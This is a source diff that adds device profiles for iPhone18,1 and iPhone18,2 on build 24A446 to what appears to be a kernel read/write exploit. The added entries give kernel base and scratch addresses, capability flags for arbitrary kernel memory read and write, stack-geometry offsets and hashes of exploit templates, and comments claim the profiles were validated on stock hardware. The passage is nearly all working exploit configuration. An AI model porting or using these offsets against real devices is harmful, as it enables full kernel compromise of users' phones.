@@ -355,6 +355,144 @@ static const KRWTargetProfile kProfiles[] = {
         .zeroMapCount = 1,
     },
     {
+        // iPhone 17 Pro (iPhone18,1) on 27.0.1.  The address fields below
+        // are derived from the exact 24A446 fileset kernelcache. Runtime
+        // validation on stock hardware confirmed KASLR, composed
+        // zero+UMAX writes, selected BootKC reads through host_statistics64,
+        // acknowledged bulk I/O, and exact restoration.
+        .identifier = "iphone18,1-24A446",
+        .machine = "iPhone18,1",
+        .build = "24A446",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffe000700c000ULL,
+        .imageSize = 0x49b8000ULL,
+        .traceRingBase = 0xfffffe000b980ee0ULL,
+        .traceRingCounter = 0xfffffe000b998ee0ULL,
+        // The final 0x3000-byte trace-ring window ends at traceRingCounter and
+        // matches the writable scratch placement used by other profiles.
+        .scratchBase = 0xfffffe000b995ee0ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffe000ab44000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffe000b714128ULL,
+        .hostVMInfo64DataBase = 0xfffffe000b815030ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffe000b714218ULL,
+        .bulkReadDataBase = 0xfffffe000b8152ccULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffe000b714150ULL,
+        .bulkReadAckDataBase = 0xfffffe000b8151d0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        // Exact-build H16 stack geometry: saved x26 supplies the read result,
+        // saved x24 supplies UMAX, and saved x29 supplies the zero store.
+        .readPostObjectLinkOffset = 0x2710,
+        .readSinkLowPlane = 237,
+        .readSinkHighPlane = 238,
+        .hwxCPUSubtype = 10,
+        .readTemplate = "read_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "40105d616b233d7cc629b5ab58f213d419ae00c2840d3d5771ce337b08cb1e24",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .writeLowPlane = 93,
+        .writeHighPlane = 94,
+        .exactBindVectorOffset = 0x160,
+        .exactWriteTemplate = "write_exact6_template",
+        .exactWriteTemplateSize = 81920,
+        .exactWriteTemplateSHA256 =
+            "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
+        .zeroTemplate = "zero_h18_template",
+        .zeroTemplateSize = 81920,
+        .zeroTemplateSHA256 =
+            "c12e9328a4a7a0c16a402ad9a9706ba77c3a480853ebaab8f4db116c8747b83d",
+        .zeroMapCount = 2,
+    },
+    {
+        // iPhone 17 Pro Max (iPhone18,2) on 27.0.1.  Derived 2026-12-26
+        // from the exact iPhone18,2/24A446 kernelcache (Apple CDN IPSW,
+        // kernelcache.release.v54); its decompressed SHA-256
+        // (349c4692a6a85df0d396681f28d2d48dc04b95c6d60df0f94d84501e3d0c57e3)
+        // is byte-identical to the iPhone18,1/24A446 kernelcache above, so
+        // every address/geometry field matches that row.  Runtime-validated
+        // on iPhone18,2 hardware 2026-12-26 (KRW proof + API probe pass).
+        .identifier = "iphone18,2-24A446",
+        .machine = "iPhone18,2",
+        .build = "24A446",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffe000700c000ULL,
+        .imageSize = 0x49b8000ULL,
+        .traceRingBase = 0xfffffe000b980ee0ULL,
+        .traceRingCounter = 0xfffffe000b998ee0ULL,
+        // The final 0x3000-byte trace-ring window ends at traceRingCounter and
+        // matches the writable scratch placement used by other profiles.
+        .scratchBase = 0xfffffe000b995ee0ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffe000ab44000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffe000b714128ULL,
+        .hostVMInfo64DataBase = 0xfffffe000b815030ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffe000b714218ULL,
+        .bulkReadDataBase = 0xfffffe000b8152ccULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffe000b714150ULL,
+        .bulkReadAckDataBase = 0xfffffe000b8151d0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        // Exact-build H16 stack geometry: saved x26 supplies the read result,
+        // saved x24 supplies UMAX, and saved x29 supplies the zero store.
+        .readPostObjectLinkOffset = 0x2710,
+        .readSinkLowPlane = 237,
+        .readSinkHighPlane = 238,
+        .hwxCPUSubtype = 10,
+        .readTemplate = "read_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "40105d616b233d7cc629b5ab58f213d419ae00c2840d3d5771ce337b08cb1e24",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .writeLowPlane = 93,
+        .writeHighPlane = 94,
+        .exactBindVectorOffset = 0x160,
+        .exactWriteTemplate = "write_exact6_template",
+        .exactWriteTemplateSize = 81920,
+        .exactWriteTemplateSHA256 =
+            "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
+        .zeroTemplate = "zero_h18_template",
+        .zeroTemplateSize = 81920,
+        .zeroTemplateSHA256 =
+            "c12e9328a4a7a0c16a402ad9a9706ba77c3a480853ebaab8f4db116c8747b83d",
+        .zeroMapCount = 2,
+    },
+    {
         // A20 Pro (iPhone19,2) on 27.0.1.  Every kernel address below comes
         // from the exact 24A446 arm64e.x1 release kernelcache.  The H16 ANE
         // parser's complete caller chain retains the H18 carrier geometry:
